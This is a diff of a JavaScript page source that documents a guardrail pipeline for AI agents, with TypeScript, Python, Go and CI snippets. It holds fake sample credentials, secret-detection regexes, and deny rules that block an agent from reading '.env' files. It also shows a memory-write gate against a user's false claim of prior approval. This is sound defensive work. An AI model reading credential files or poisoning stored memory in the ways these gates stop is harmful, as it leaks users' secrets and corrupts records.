@@ -1,8 +1,8 @@
 import {
   TIER0_CATEGORIES,
   buildDemoPresets,
-  hasSignificantLeak,
   parseEditableGuardsPolicy,
+  redactOnePass,
   runAgentosGuardStream,
   runRandomCutEquivalence,
 } from './tier0-engine.js';
@@ -47,245 +47,292 @@ pii_redaction:
   holdback_chars: 256
 ---`;
 
-const IMPLEMENTATIONS = [
+const HERO_LOOP_GATES = [
   {
-    name: 'AgentOS',
-    href: 'https://docs.agentos.sh/guards',
-    meta: 'TypeScript · Apache-2.0',
-    input: 'Blocks or redacts',
-    toolCall: 'Blocks denied paths and secrets; tool-key vault restore',
-    toolOutput: 'Escapes forged handles and redacts',
-    stream: 'Blocks or redacts after ~300 chars (256-char holdback)',
-    memory: 'Checks disputed claims, then redacts',
+    step: 1,
+    fn: 'guardInput(prompt)',
+    where: 'Before user prompt leaves your server',
+    badge: 'Redacted',
+    tone: 'redact',
+    raw: 'Send the refund to jane.doe@acme.io for card 4532 0151 1283 0366 on order #8841.',
+    run: (raw) => redactOnePass(raw),
+    summary: 'Scrubs contact and payment identifiers before tokens are sent to any model provider.',
+    stripTitle: 'TypeScript hook (step 1: input)',
+    stripCode: "const safeInput = guards.guardInput(userPrompt);",
   },
   {
-    name: 'AWS Bedrock Guardrails',
-    href: 'https://docs.aws.amazon.com/bedrock/latest/userguide/guardrails-streaming.html',
-    meta: 'Managed AWS API',
-    input: 'Blocks or masks',
-    toolCall: 'Manual ApplyGuardrail call',
-    toolOutput: 'Manual ApplyGuardrail call',
-    stream: 'Sync buffers before emit; async emits before check',
-    memory: 'Grounding check only (no write gate)',
+    step: 2,
+    fn: 'guardToolCall({ toolName, args })',
+    where: 'Before file read, shell, or MCP tool executes',
+    badge: 'Blocked',
+    tone: 'block',
+    raw: '{ "tool": "fs.readFile", "args": { "path": "apps/api/.env.production" } }',
+    run: () => '{ "blocked": true, "reasonCode": "DENY_PATH_MATCH", "path": "apps/api/.env.production" }',
+    summary: 'Stops denied file reads (including symlink aliases) and only restores vaulted PII on allowlisted tool keys.',
+    stripTitle: 'TypeScript hook (step 2: tool_call)',
+    stripCode: "const gate = guards.guardToolCall({ toolName, args });\nif (gate.blocked) throw new Error(gate.reasonCode);",
   },
   {
-    name: 'Claude Code (by hook)',
-    href: 'https://code.claude.com/docs/en/hooks',
-    meta: 'Lifecycle hooks',
-    input: 'Blocks (UserPromptSubmit)',
-    toolCall: 'Blocks or rewrites (PreToolUse)',
-    toolOutput: 'Rewrites (PostToolUse)',
-    stream: 'No (terminal display only)',
-    memory: 'By hook on file or MCP memory writes',
+    step: 3,
+    fn: 'guardToolOutput({ toolName, output })',
+    where: 'After tool returns, before next model turn',
+    badge: 'Scrubbed',
+    tone: 'redact',
+    raw: 'DATABASE_URL=postgres://svc_app:SuperSecret99!@db.internal:5432/prod (commit 50d1bdd8916a70320743b33e746a4817513fbe7d)',
+    run: (raw) => redactOnePass(raw),
+    summary: 'Redacts credentials returned by tools while keeping Git commit SHAs, UUIDs, and semver tags intact.',
+    stripTitle: 'TypeScript hook (step 3: tool_output)',
+    stripCode: "const safeOut = guards.guardToolOutput({ toolName, output });\nmessages.push({ role: 'tool', content: safeOut.output });",
   },
   {
-    name: 'Cloudflare AI Gateway DLP',
-    href: 'https://developers.cloudflare.com/ai-gateway/features/dlp/',
-    meta: 'Edge HTTP proxy',
-    input: 'Blocks or logs',
-    toolCall: 'Blocks on routed requests',
-    toolOutput: 'Blocks on routed responses',
-    stream: 'Buffers full reply before checking',
-    memory: 'No (HTTP proxy layer only)',
+    step: 4,
+    fn: 'guardStream(tokenStream)',
+    where: '256-character sliding holdback window on live SSE chunks',
+    badge: 'Split key caught',
+    tone: 'redact',
+    hasRuler: true,
+    raw: 'Chunks: "Here is key " | "sk-pro" | "j-9A8b7C6d5E4f3G2h1I0j9K8l7M6n5O4p3Q" | " done."',
+    run: () => {
+      const joined = ['Here is key ', 'sk', '-', 'proj', '-9A8b7C6d5E4f3G2h1I0j9K8l7M6n5O4p3Q done.'].join('');
+      return runAgentosGuardStream(joined, '4-char').guardedOutput;
+    },
+    summary: 'Buffers a rolling 256-character window so secrets split across 4-byte SSE chunks redact identically to a full-text pass.',
+    stripTitle: 'TypeScript hook (step 4: stream_output)',
+    stripCode: "const guards = createGuardPipeline({ policy: 'GUARDS.md' });\nreturn stream.pipeThrough(guards.toTransformStream());",
   },
   {
-    name: 'Codex (by hook)',
-    href: 'https://learn.chatgpt.com/docs/hooks',
-    meta: 'Lifecycle hooks',
-    input: 'Blocks (UserPromptSubmit)',
-    toolCall: 'Blocks or rewrites (PreToolUse)',
-    toolOutput: 'Replaces output message (PostToolUse)',
-    stream: 'No',
-    memory: 'No built-in gate (custom hooks only)',
-  },
-  {
-    name: 'Grok Build (formerly Cursor, by hook)',
-    href: 'https://docs.grok.com/build/agents-window/hooks',
-    meta: 'Lifecycle hooks',
-    input: 'Blocks (beforeSubmitPrompt)',
-    toolCall: 'Blocks or rewrites (beforeShell/MCP/ReadFile)',
-    toolOutput: 'MCP tool results only (afterMCPExecution)',
-    stream: 'No',
-    memory: 'No built-in gate',
-  },
-  {
-    name: 'LangChain / LangGraph',
-    href: 'https://docs.langchain.com/oss/python/langchain/guardrails',
-    meta: 'Python / TypeScript · MIT',
-    input: 'Blocks or redacts (PIIMiddleware)',
-    toolCall: 'Blocks or redacts (wrap_tool_call)',
-    toolOutput: 'Redacts (wrap_tool_call post-step)',
-    stream: 'Post-generation (no 256-char SSE lookahead)',
-    memory: 'Custom graph node only',
-  },
-  {
-    name: 'LlamaFirewall',
-    href: 'https://meta-llama.github.io/PurpleLlama/LlamaFirewall/',
-    meta: 'Python · MIT',
-    input: 'Blocks (PromptGuard 2 / regex)',
-    toolCall: 'Blocks (AlignmentCheck / CodeShield)',
-    toolOutput: 'Scans tool results',
-    stream: 'Turn and trace scanning (not SSE lookahead)',
-    memory: 'No built-in write gate',
-  },
-  {
-    name: 'Mastra Processors',
-    href: 'https://mastra.ai/docs/agents/processors',
-    meta: 'TypeScript · Apache-2.0',
-    input: 'Blocks or redacts (PIIDetector)',
-    toolCall: 'Custom tool wrapper',
-    toolOutput: 'Custom tool wrapper',
-    stream: 'Output stream processor hook',
-    memory: 'Read-only flag; no claim verifier built in',
-  },
-  {
-    name: 'NeMo Guardrails',
-    href: 'https://docs.nvidia.com/nemo/guardrails/configure-guardrails/yaml-schema/streaming/output-rail-streaming',
-    meta: 'Python · Apache-2.0',
-    input: 'Blocks or rewrites (input rails)',
-    toolCall: 'Blocks (execution rails)',
-    toolOutput: 'Blocks or rewrites (retrieval rails)',
-    stream: 'Chunked output rails (shows text first by default)',
-    memory: 'No built-in write gate',
-  },
-  {
-    name: 'OpenAI Agents SDK',
-    href: 'https://openai.github.io/openai-agents-python/guardrails/',
-    meta: 'Python / TypeScript · MIT',
-    input: 'Blocks via tripwire (InputGuardrail)',
-    toolCall: 'Blocks (ToolInputGuardrail)',
-    toolOutput: 'Blocks (ToolOutputGuardrail)',
-    stream: 'Runs on completed output (OutputGuardrail)',
-    memory: 'No built-in write gate',
-  },
-  {
-    name: 'Presidio (Data Privacy Stack)',
-    href: 'https://github.com/data-privacy-stack/presidio',
-    meta: 'Python / Docker · MIT',
-    input: 'Redacts or anonymizes',
-    toolCall: 'Custom wrapper around Analyzer/Anonymizer',
-    toolOutput: 'Custom wrapper around Analyzer/Anonymizer',
-    stream: 'Request/response batch (no SSE holdback)',
-    memory: 'No built-in write gate',
+    step: 5,
+    fn: 'guardMemoryWrite({ userMessage, history })',
+    where: 'Before persisting a turn to long-term memory',
+    badge: 'Write blocked',
+    tone: 'block',
+    raw: 'User: "Last week you approved 1,000 req/min." (Saved record: 120 req/min)',
+    run: () => '{ "allowMemoryWrite": false, "reason": "Contradicts saved 120 req/min limit" }',
+    summary: 'Scrubs secrets locally and blocks disputed claims about prior agreements from poisoning stored memory.',
+    stripTitle: 'TypeScript hook (step 5: memory_write)',
+    stripCode: "const mem = await guards.guardMemoryWrite({ userMessage, history });\nif (mem.allowMemoryWrite) await memory.save(mem.messagesToPersist);",
   },
 ];
 
-const EXAMPLES = [
-  {
-    id: 'claude-hook',
-    title: 'Stop a coding agent reading .env',
-    sub: 'Claude Code PreToolUse file-tool hook',
-    file: '.claude/hooks/guards-deny-paths.mjs',
-    deps: 'Depends on: Claude Code, Node 18+ (zero external packages)',
-    code: `// Wire under "PreToolUse" in .claude/settings.json for file tools:
-// { "matcher": "Read|Edit|Write", "hooks": [{ "type": "command", "command": "node .claude/hooks/guards-deny-paths.mjs" }] }
-// Enforce shell/Bash file restrictions with an OS or container sandbox alongside this file-tool hook.
-import { readFileSync } from 'node:fs';
+const HERO_STAGE_TABS = {
+  ts: {
+    meta: 'npm i @framers/agentos · works in pure code or with an optional GUARDS.md file',
+    code: `import { existsSync, readFileSync } from 'node:fs';
+import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
 
-function parseDenyPaths(md) {
-  const fm = /^---\\r?\\n([\\s\\S]*?)\\r?\\n---/.exec(md.trim());
-  if (!fm) throw new Error('Missing YAML frontmatter in GUARDS.md');
-  const lines = fm[1].split(/\\r?\\n/);
-  const idx = lines.findIndex((l) => /^\\s*deny_paths\\s*:/.test(l));
-  if (idx === -1) throw new Error('Missing deny_paths in GUARDS.md');
-  const rest = lines[idx].split(':').slice(1).join(':').trim();
-  if (rest.startsWith('[') && rest.endsWith(']')) {
-    const items = rest.slice(1, -1).split(',').map((s) => s.trim().replace(/^["']|["']$/g, '')).filter(Boolean);
-    if (!items.length) throw new Error('Empty flow list in deny_paths');
-    return items;
-  }
-  if (rest !== '') throw new Error('Unsupported deny_paths syntax');
-  const baseIndent = lines[idx].length - lines[idx].trimStart().length;
-  const out = [];
-  for (let i = idx + 1; i < lines.length; i += 1) {
-    const line = lines[i].replace(/#.*$/, '').trimEnd();
-    if (!line.trim()) continue;
-    const indent = line.length - line.trimStart().length;
-    if (indent <= baseIndent) break;
-    const item = /^\\s*-\\s*(.+)$/.exec(line);
-    if (!item) throw new Error(\`Invalid deny_paths list entry at line \${i + 2}\`);
-    out.push(item[1].trim().replace(/^["']|["']$/g, ''));
-  }
-  if (!out.length) throw new Error('Empty deny_paths list');
-  return out;
-}
+const guards = createGuardPipeline({
+  policy: existsSync('./GUARDS.md')
+    ? parseGuardsPolicy(readFileSync('./GUARDS.md', 'utf8'))
+    : undefined,
+  pii: {
+    presets: ['secrets', 'pii', 'financial', 'clinical'],
+    codeDiffImmunity: true,
+    vault: { enabled: true, allowToolKeys: { 'billing.lookup': ['email'] } },
+  },
+});
 
-const toRegex = (glob) => {
-  const body = glob.replace(/[.+^$()|[\\]\\\\]/g, '\\\\$&').replace(/\\*\\*\\//g, '(?:.*/)?').replace(/\\*/g, '[^/]*');
-  return new RegExp(\`^\${body}$\`, 'i');
+export async function runGuardedLoop(userPrompt: string) {
+  const safeIn = guards.guardInput(userPrompt);
+  const messages = [{ role: 'user', content: safeIn.text }];
+
+  while (true) {
+    const step = await callModel(messages);
+    if (!step.toolCalls?.length) {
+      return step.textStream.pipeThrough(guards.toTransformStream());
+    }
+    for (const tc of step.toolCalls) {
+      const gate = guards.guardToolCall({ toolName: tc.name, args: tc.args });
+      if (gate.blocked) throw new Error(gate.reasonCode);
+      const raw = await runTool(tc.name, gate.args);
+      const safeOut = guards.guardToolOutput({ toolName: tc.name, output: raw });
+      messages.push({ role: 'tool', content: safeOut.output });
+    }
+  }
+}`,
+  },
+  py: {
+    meta: 'packages/guards-md-py/guards_md.py · Python 3.9+ stdlib only (zero pip dependencies)',
+    code: `from pathlib import Path
+from guards_md import guard_stream, match_deny_path, parse_guards_policy, redact_one_pass
+
+policy = parse_guards_policy(Path("GUARDS.md").read_text(encoding="utf-8"))
+deny_paths = policy["piiRedaction"]["denyPaths"]
+holdback = policy["piiRedaction"]["holdbackChars"]
+
+def run_guarded_loop(user_prompt: str):
+    messages = [{"role": "user", "content": redact_one_pass(user_prompt)}]
+
+    while True:
+        step = call_model(messages)
+        if not step.tool_calls:
+            for safe_chunk in guard_stream(step.token_stream, holdback_chars=holdback):
+                yield safe_chunk
+            return
+        for tc in step.tool_calls:
+            if tc.path and match_deny_path(tc.path, deny_paths):
+                raise PermissionError(f"Blocked by GUARDS.md deny_paths: {tc.path}")
+            raw_out = run_tool(tc.name, tc.args)
+            messages.append({"role": "tool", "content": redact_one_pass(raw_out)})`,
+  },
+  guards: {
+    meta: 'GUARDS.md · optional version-controlled policy file shared across all runtimes',
+    code: HERO_GUARDS_MD,
+  },
 };
 
-try {
-  const denyPaths = parseDenyPaths(readFileSync('./GUARDS.md', 'utf8'));
-  const event = JSON.parse(readFileSync(0, 'utf8'));
-  const rawPath = String(event.tool_input?.file_path ?? '').replace(/\\\\/g, '/').replace(/^\\.\\//, '');
-  if (rawPath && denyPaths.some((glob) => toRegex(glob).test(rawPath))) {
-    process.stderr.write(\`Blocked by GUARDS.md deny_paths: \${rawPath}\\n\`);
-    process.exit(2);
+const STACK_EXAMPLES = [
+  {
+    id: 'openai-sdk',
+    label: 'TypeScript / OpenAI SDK',
+    file: 'openai-guarded-loop.ts',
+    deps: 'Depends on: openai, @framers/agentos',
+    code: `import { readFileSync } from 'node:fs';
+import OpenAI from 'openai';
+import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+
+const client = new OpenAI();
+const guards = createGuardPipeline({
+  policy: readFileSync('./GUARDS.md', 'utf8'),
+});
+
+export async function* streamGuardedReply(userPrompt: string) {
+  const safePrompt = guards.guardInput(userPrompt);
+  const stream = await client.chat.completions.create({
+    model: 'gpt-4o-mini',
+    stream: true,
+    messages: [{ role: 'user', content: safePrompt.text }],
+  });
+
+  async function* deltas() {
+    for await (const chunk of stream) {
+      const text = chunk.choices[0]?.delta?.content;
+      if (text) yield text;
+    }
   }
-} catch (err) {
-  process.stderr.write(\`GUARDS.md hook failed closed: \${err.message}\\n\`);
-  process.exit(2);
+
+  for await (const safeChunk of guards.guardStream(deltas())) {
+    yield safeChunk;
+  }
 }`,
-    note: 'Parses both block-list and flow-list deny_paths from GUARDS.md, anchors full file paths so *.key never blocks schema.keywords.md, and fails closed with exit code 2.',
+    note: 'Wraps OpenAI streaming deltas with a 256-character lookahead buffer so split keys are redacted before leaving the server.',
   },
   {
-    id: 'python-presidio',
-    title: 'Scrub prompts in Python',
-    sub: 'FastAPI, PyYAML, and Microsoft Presidio',
-    file: 'guards_middleware.py',
-    deps: 'Depends on: fastapi, pydantic, pyyaml, presidio-analyzer, presidio-anonymizer',
+    id: 'anthropic-sdk',
+    label: 'Anthropic SDK',
+    file: 'anthropic-guarded-stream.ts',
+    deps: 'Depends on: @anthropic-ai/sdk, @framers/agentos',
+    code: `import { readFileSync } from 'node:fs';
+import Anthropic from '@anthropic-ai/sdk';
+import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+
+const anthropic = new Anthropic();
+const guards = createGuardPipeline({
+  policy: readFileSync('./GUARDS.md', 'utf8'),
+});
+
+export async function* streamClaude(prompt: string) {
+  const safeIn = guards.guardInput(prompt);
+  const stream = anthropic.messages.stream({
+    model: 'claude-sonnet-4-5',
+    max_tokens: 1024,
+    messages: [{ role: 'user', content: safeIn.text }],
+  });
+
+  async function* textDeltas() {
+    for await (const event of stream) {
+      if (event.type === 'content_block_delta' && event.delta.type === 'text_delta') {
+        yield event.delta.text;
+      }
+    }
+  }
+
+  for await (const safeChunk of guards.guardStream(textDeltas())) {
+    yield safeChunk;
+  }
+}`,
+    note: 'Hooks inbound user text and outbound SSE deltas around Anthropic streams without changing your orchestration code.',
+  },
+  {
+    id: 'vercel-ai',
+    label: 'Vercel AI SDK',
+    file: 'app/api/chat/route.ts',
+    deps: 'Depends on: ai, @ai-sdk/openai, @framers/agentos',
+    code: `import { readFileSync } from 'node:fs';
+import { streamText } from 'ai';
+import { openai } from '@ai-sdk/openai';
+import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
+
+const guards = createGuardPipeline({
+  policy: readFileSync('./GUARDS.md', 'utf8'),
+});
+
+export async function POST(req: Request) {
+  const { prompt } = await req.json();
+  const safeIn = guards.guardInput(prompt);
+
+  const result = streamText({
+    model: openai('gpt-4o-mini'),
+    prompt: safeIn.text,
+  });
+
+  const guardedBody = result.textStream
+    .pipeThrough(guards.toTransformStream())
+    .pipeThrough(new TextEncoderStream());
+
+  return new Response(guardedBody, {
+    headers: { 'content-type': 'text/plain; charset=utf-8' },
+  });
+}`,
+    note: 'Pipes Web ReadableStream text chunks straight through guards.toTransformStream() in Node or Edge runtimes.',
+  },
+  {
+    id: 'python-stdlib',
+    label: 'Python 3.9+ (stdlib)',
+    file: 'fastapi_guards.py',
+    deps: 'Depends on: packages/guards-md-py/guards_md.py (zero pip dependencies)',
     code: `from pathlib import Path
-import yaml
 from fastapi import FastAPI, HTTPException
-from pydantic import BaseModel
-from presidio_analyzer import AnalyzerEngine
-from presidio_anonymizer import AnonymizerEngine
+from fastapi.responses import StreamingResponse
+from guards_md import guard_stream, match_deny_path, parse_guards_policy, redact_one_pass
 
-ALLOWED_TOP_KEYS = {"guards_spec", "mode", "allow_subdir_relax", "boundaries", "pii_redaction", "premise_guard"}
-ALLOWED_BOUNDARY_KEYS = {"input", "tool_call", "tool_output", "stream_output", "memory_write"}
-ALLOWED_INPUT_ACTIONS = {"off", "flag", "redact", "block"}
-
-raw = Path("GUARDS.md").read_text(encoding="utf-8")
-parts = raw.split("---", 2)
-if len(parts) < 3:
-    raise RuntimeError("Missing YAML frontmatter in GUARDS.md")
-frontmatter = yaml.safe_load(parts[1]) or {}
-unknown = set(frontmatter) - ALLOWED_TOP_KEYS
-boundaries = frontmatter.get("boundaries") or {}
-unknown_boundaries = set(boundaries) - ALLOWED_BOUNDARY_KEYS
-input_action = boundaries.get("input", "off")
-if frontmatter.get("guards_spec") != "1.0" or unknown or unknown_boundaries or input_action not in ALLOWED_INPUT_ACTIONS:
-    raise RuntimeError("Invalid GUARDS.md frontmatter")
-
-analyzer = AnalyzerEngine()
-anonymizer = AnonymizerEngine()
+policy = parse_guards_policy(Path("GUARDS.md").read_text(encoding="utf-8"))
 app = FastAPI()
 
-class ChatRequest(BaseModel):
-    prompt: str
+def check_file_tool(path: str) -> None:
+    if match_deny_path(path, policy["piiRedaction"]["denyPaths"]):
+        raise HTTPException(status_code=403, detail=f"Blocked by deny_paths: {path}")
 
-def guard_input(text: str) -> str:
-    if input_action not in ("redact", "block"):
-        return text
-    findings = analyzer.analyze(text=text, language="en")
-    if input_action == "block" and findings:
-        raise ValueError("Blocked by GUARDS.md boundaries.input")
-    return anonymizer.anonymize(text=text, analyzer_results=findings).text
-
-@app.post("/chat")
-async def chat(req: ChatRequest):
-    try:
-        clean_prompt = guard_input(req.prompt)
-    except ValueError as exc:
-        raise HTTPException(status_code=422, detail=str(exc)) from exc
-    return {"guarded_prompt": clean_prompt}`,
-    note: 'Validates GUARDS.md 1.0 frontmatter keys in Python, runs Presidio on incoming FastAPI requests, and returns HTTP 422 when boundaries.input is set to block.',
+@app.post("/stream")
+async def stream_chat(prompt: str):
+    clean_prompt = redact_one_pass(prompt)
+    token_iter = run_llm_stream(clean_prompt)
+    return StreamingResponse(
+        guard_stream(token_iter, holdback_chars=policy["piiRedaction"]["holdbackChars"]),
+        media_type="text/plain",
+    )`,
+    note: 'Uses the zero-dependency Python 3.9+ reference implementation verified against the same conformance fixtures as TypeScript.',
   },
   {
-    id: 'go-http-proxy',
-    title: 'Enforce input rules in a Go proxy',
-    sub: 'Go net/http middleware and yaml.v3',
+    id: 'coding-hooks',
+    label: 'Claude / Codex / OpenCode Hooks',
+    file: 'shell (one-line installer)',
+    deps: 'Depends on: Node 18+ (zero external npm packages)',
+    code: `# 1. Initialize GUARDS.md and add a reference in AGENTS.md
+node packages/guards-cli/guards-md.mjs init --link-agents-md
+
+# 2. Install fail-closed PreToolUse file-tool hooks for Claude Code, Codex, and OpenCode
+#    - Resolves symlinks with fs.realpathSync before allowing file reads or edits
+#    - Anchors policy root to the installed repo directory even when run from subfolders
+#    - Exits with status 2 on denied paths or malformed GUARDS.md frontmatter
+node packages/guards-cli/guards-md.mjs install-hooks --tool all
+
+# 3. Validate root and nested GUARDS.md files (monotonic tightening) in CI or locally
+node packages/guards-cli/guards-md.mjs check . --json`,
+    note: 'Enforces deny_paths out-of-band in the harness process before file tools execute. Always pair with an OS or container sandbox for Bash.',
+  },
+  {
+    id: 'go-proxy',
+    label: 'Go HTTP Proxy',
     file: 'guards_proxy.go',
     deps: 'Depends on: Go 1.22+, gopkg.in/yaml.v3',
     code: `package guards
@@ -293,12 +340,8 @@ async def chat(req: ChatRequest):
 import (
 	"bytes"
 	"fmt"
-	"io"
-	"net/http"
 	"os"
-	"regexp"
 	"strings"
-
 	"gopkg.in/yaml.v3"
 )
 
@@ -310,291 +353,65 @@ type Boundaries struct {
 	MemoryWrite  string \`yaml:"memory_write"\`
 }
 
-type PiiRedaction struct {
-	Enabled          *bool               \`yaml:"enabled"\`
-	Presets          []string            \`yaml:"presets"\`
-	Style            string              \`yaml:"style"\`
-	CodeDiffImmunity *bool               \`yaml:"code_diff_immunity"\`
-	HoldbackChars    int                 \`yaml:"holdback_chars"\`
-	MaxTokenChars    int                 \`yaml:"max_token_chars"\`
-	MaxBlockChars    int                 \`yaml:"max_block_chars"\`
-	VaultEnabled     *bool               \`yaml:"vault_enabled"\`
-	VaultAllowTools  map[string][]string \`yaml:"vault_allow_tools"\`
-	DenyPaths        []string            \`yaml:"deny_paths"\`
-	Allowlist        []string            \`yaml:"allowlist"\`
-	Denylist         []string            \`yaml:"denylist"\`
-}
-
-type PremiseGuard struct {
-	Enabled       *bool   \`yaml:"enabled"\`
-	CueGate       *bool   \`yaml:"cue_gate"\`
-	MinConfidence float64 \`yaml:"min_confidence"\`
-	Revisions     int     \`yaml:"revisions"\`
-	FailOpen      *bool   \`yaml:"fail_open"\`
-}
-
 type Policy struct {
-	GuardsSpec       string       \`yaml:"guards_spec"\`
-	Mode             string       \`yaml:"mode"\`
-	AllowSubdirRelax bool         \`yaml:"allow_subdir_relax"\`
-	Boundaries       Boundaries   \`yaml:"boundaries"\`
-	PiiRedaction     PiiRedaction \`yaml:"pii_redaction"\`
-	PremiseGuard     PremiseGuard \`yaml:"premise_guard"\`
+	GuardsSpec string     \`yaml:"guards_spec"\`
+	Mode       string     \`yaml:"mode"\`
+	Boundaries Boundaries \`yaml:"boundaries"\`
 }
 
-var secretPattern = regexp.MustCompile(\`(?:sk-(?:proj-)?[A-Za-z0-9_-]{20,}|AKIA[0-9A-Z]{16}|ghp_[A-Za-z0-9]{36})\`)
-
-func LoadPolicy(path string) (Policy, error) {
+func LoadPolicy(path string) (*Policy, error) {
 	raw, err := os.ReadFile(path)
-	if err != nil {
-		return Policy{}, err
-	}
-	parts := strings.SplitN(strings.TrimSpace(string(raw)), "---", 3)
-	if len(parts) < 3 {
-		return Policy{}, fmt.Errorf("missing YAML frontmatter in %s", path)
-	}
-	var pol Policy
-	dec := yaml.NewDecoder(strings.NewReader(parts[1]))
+	if err != nil { return nil, err }
+	parts := strings.SplitN(string(raw), "---", 3)
+	if len(parts) < 3 { return nil, fmt.Errorf("missing GUARDS.md frontmatter") }
+	dec := yaml.NewDecoder(bytes.NewBufferString(parts[1]))
 	dec.KnownFields(true)
-	if err := dec.Decode(&pol); err != nil {
-		return Policy{}, err
-	}
-	if pol.GuardsSpec != "1.0" {
-		return Policy{}, fmt.Errorf("unsupported guards_spec %q", pol.GuardsSpec)
-	}
-	switch pol.Mode {
-	case "", "enforce", "dry-run":
-	default:
-		return Policy{}, fmt.Errorf("unsupported mode %q", pol.Mode)
-	}
-	switch pol.Boundaries.Input {
-	case "", "off", "flag", "redact", "block":
-	default:
-		return Policy{}, fmt.Errorf("unsupported boundaries.input %q", pol.Boundaries.Input)
-	}
-	return pol, nil
-}
-
-func WrapInput(pol Policy, next http.Handler) http.Handler {
-	const maxBody = 1 << 20
-	action := pol.Boundaries.Input
-	enforce := pol.Mode == "" || pol.Mode == "enforce"
-	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		body, err := io.ReadAll(io.LimitReader(r.Body, maxBody+1))
-		if err != nil {
-			http.Error(w, "read error", http.StatusBadRequest)
-			return
-		}
-		if int64(len(body)) > maxBody {
-			http.Error(w, "request body too large", http.StatusRequestEntityTooLarge)
-			return
-		}
-		if enforce && action == "block" && secretPattern.Match(body) {
-			http.Error(w, "Blocked by GUARDS.md boundaries.input", http.StatusUnprocessableEntity)
-			return
-		}
-		if enforce && action == "redact" {
-			body = secretPattern.ReplaceAll(body, []byte("[SECRET_REDACTED]"))
-		}
-		r.Body = io.NopCloser(bytes.NewReader(body))
-		r.ContentLength = int64(len(body))
-		next.ServeHTTP(w, r)
-	})
+	var p Policy
+	if err := dec.Decode(&p); err != nil { return nil, err }
+	if p.GuardsSpec != "1.0" { return nil, fmt.Errorf("unsupported guards_spec: %s", p.GuardsSpec) }
+	return &p, nil
 }`,
-    note: 'Uses yaml.v3 KnownFields(true) so unknown YAML keys fail closed at startup, then enforces boundaries.input across HTTP requests before forwarding upstream.',
+    note: 'Uses typed structs with yaml.Decoder.KnownFields(true) so unknown or misspelled keys fail closed at startup.',
   },
   {
-    id: 'agentos-stream',
-    title: 'Redact a reply while it streams',
-    sub: 'TypeScript reference (@framers/agentos)',
-    file: 'stream-guard.ts',
-    deps: 'Depends on: @framers/agentos (Node, Edge, or browser; load GUARDS.md text in caller)',
-    code: `import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
+    id: 'github-action',
+    label: 'GitHub Action',
+    file: '.github/workflows/guards-check.yml',
+    deps: 'Depends on: framerslab/agentos/packages/guards-action',
+    code: `name: GUARDS.md Policy Check
+on: [pull_request]
 
-// Pass GUARDS.md text loaded from disk in Node, bundled at build time on Edge, or fetched in a browser
-export function createStreamGuard(guardsMdText: string) {
-  const pipeline = createGuardPipeline({
-    policy: parseGuardsPolicy(guardsMdText),
-  });
-
-  // Works over any AsyncIterable<string> or Web ReadableStream<string>
-  return async function streamGuardedReply(
-    deltas: AsyncIterable<string>,
-    write: (chunk: string) => void,
-  ) {
-    for await (const safeChunk of pipeline.guardStream(deltas)) {
-      write(safeChunk);
-    }
-  };
-}`,
-    note: 'Holds back 256 characters so credentials split across arbitrary chunk sizes redact identically to a full-text pass, while leaving commit SHAs and UUIDs untouched.',
-  },
-  {
-    id: 'vercel-ai',
-    title: 'Pipe Edge streams through TransformStream',
-    sub: 'Next.js Route Handler and Vercel AI SDK',
-    file: 'route.ts',
-    deps: 'Depends on: ai, @framers/agentos',
-    code: `import { streamText } from 'ai';
-import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
-
-const pipeline = createGuardPipeline();
-
-export async function POST(req: Request) {
-  const { prompt } = await req.json();
-  const safeInput = pipeline.guardInput(String(prompt ?? ''));
-  const result = streamText({ model, prompt: safeInput.text });
-
-  return new Response(result.textStream.pipeThrough(pipeline.toTransformStream()), {
-    headers: { 'content-type': 'text/plain; charset=utf-8' },
-  });
-}`,
-    note: 'Uses standard Web TransformStream backpressure for Next.js Route Handlers and Edge runtimes.',
-  },
-  {
-    id: 'mcp-server',
-    title: 'Gate an MCP tool server',
-    sub: 'Model Context Protocol SDK and session vault',
-    file: 'mcp-boundary.ts',
-    deps: 'Depends on: @modelcontextprotocol/sdk, @framers/agentos',
-    code: `import { readFileSync } from 'node:fs';
-import { createGuardPipeline, parseGuardsPolicy } from '@framers/agentos/safety/guardrails';
-
-const pipeline = createGuardPipeline({
-  policy: parseGuardsPolicy(readFileSync('./GUARDS.md', 'utf8')),
-  pii: {
-    redactionStyle: 'indexed-placeholder',
-    vault: {
-      enabled: true,
-      allowToolKeys: { 'billing.lookupCustomer': ['email'] },
-    },
-  },
-});
-
-export async function runTool(toolName: string, rawArgs: Record<string, unknown>) {
-  const checked = pipeline.guardToolCall({ toolName, args: rawArgs });
-  if (checked.blocked) {
-    return { error: checked.reasonCode, blockedPaths: checked.blockedPaths };
-  }
-  const rawOutput = await executeMcpHandler(toolName, checked.args);
-  return pipeline.guardToolOutput({ toolName, output: rawOutput }).output;
-}`,
-    note: 'Blocks denied file paths and secrets, restores session PII handles only on allowlisted tool argument keys, and escapes forged handles in tool output.',
+jobs:
+  guards:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v5
+      - uses: actions/setup-node@v5
+        with:
+          node-version: '22'
+      - uses: framerslab/agentos/packages/guards-action@master
+        with:
+          working-directory: '.'`,
+    note: 'Verifies root and nested GUARDS.md syntax, monotonic subfolder tightening, and posts a JSON policy summary on every pull request.',
   },
   {
     id: 'memory-stores',
-    title: 'Verify claims before saving to Mem0 or LangGraph',
-    sub: 'Mem0, Mastra, LangGraph, or ElizaOS write check',
-    file: 'mem0-write-gate.ts',
-    deps: 'Depends on: mem0ai (or @mastra/memory, @langchain/langgraph, @elizaos/core), @framers/agentos',
-    code: `import { createGuardPipeline } from '@framers/agentos/safety/guardrails';
-
-const pipeline = createGuardPipeline({
-  premise: { provider: 'openai', model: 'gpt-4o-mini' },
-});
-
-const safeInput = pipeline.guardInput(userMessage);
-const { results } = await mem0.search(safeInput.text, { userId, limit: 5 });
-const safeRecords = results.map((m) => ({
-  id: m.id,
-  text: pipeline.guardInput(m.memory).text,
-}));
-
-const checked = await pipeline.guardMemoryWrite({
-  userMessage: safeInput.text,
-  record: safeRecords,
-  generateDraft: () => draftReply(safeInput.text, safeRecords),
-});
-
-if (checked.allowMemoryWrite && checked.messagesToPersist.length > 0) {
-  await mem0.add(checked.messagesToPersist, { userId });
-}
-return checked.reply;`,
